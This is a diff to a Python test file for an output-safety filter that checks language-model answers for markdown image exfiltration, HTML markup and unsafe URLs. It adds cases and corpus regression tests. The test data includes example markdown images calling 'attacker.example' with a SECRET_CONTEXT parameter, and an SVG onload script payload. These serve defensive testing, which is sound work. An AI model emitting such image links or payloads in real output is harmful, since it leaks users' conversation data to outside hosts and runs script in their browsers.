@@ -37,7 +37,12 @@ def test_benign_answers_pass(text: str) -> None:
         ("![s](//attacker.example/p.png?d=SECRET_CONTEXT)", "markdown_image"),
         ("![s](//attacker.example/p.png?d=SECRET_CONTEXT)", "protocol_relative_url"),
         ("![s](https://www.sc.gov.cn/policy/1.html)", "markdown_image"),
-        ("! [s](x)", "markdown_image"),
+        # Not an image in CommonMark/marked ("!" then a link); still rejected
+        # because the link target is relative.
+        ("! [s](x)", "relative_link_target"),
+        ("![a [nested] label](https://evil.example/x.png)", "markdown_image"),
+        ("收入a<b and c>d时", "html_markup"),
+        ("<div 且>\n内容", "html_markup"),
         ("<img src=//a.cn/x>", "html_markup"),
         ("<IMG SRC='https://a.cn/x'", "html_markup"),
         ("<svg/onload=alert(1)>", "html_markup"),
@@ -88,7 +93,7 @@ def test_report_is_bounded_and_serialisable() -> None:
     report = inspect_model_output(text, ())
     payload = report.as_dict()
     assert payload["safe"] is False
-    assert payload["policy"] == "output-safety-v1"
+    assert payload["policy"] == "output-safety-v2"
     assert len(payload["violations"]) == 10
     assert all(len(item["excerpt"]) <= 80 for item in payload["violations"])
 
@@ -115,3 +120,34 @@ def test_report_is_bounded_and_serialisable() -> None:
 )
 def test_is_safe_external_url(url: str, expected: bool) -> None:
     assert is_safe_external_url(url) is expected
+
+
+def _corpus() -> dict[str, list[str]]:
+    import json
+    from pathlib import Path
+
+    path = Path(__file__).resolve().parents[1] / "fixtures" / "output_safety_corpus.json"
+    return json.loads(path.read_text("utf-8"))  # type: ignore[no-any-return]
+
+
+def test_corpus_legitimate_answers_are_not_refused() -> None:
+    """Regression set for false refusals (checked against marked by
+    scripts/audit/output_safety_differential.py)."""
+
+    corpus = _corpus()
+    refused = [
+        text
+        for text in corpus["legitimate"]
+        if not inspect_model_output(text, corpus["allowed_urls"]).safe
+    ]
+    assert refused == []
+
+
+def test_corpus_adversarial_outputs_are_all_rejected() -> None:
+    corpus = _corpus()
+    accepted = [
+        text
+        for text in corpus["adversarial"]
+        if inspect_model_output(text, corpus["allowed_urls"]).safe
+    ]
+    assert accepted == []
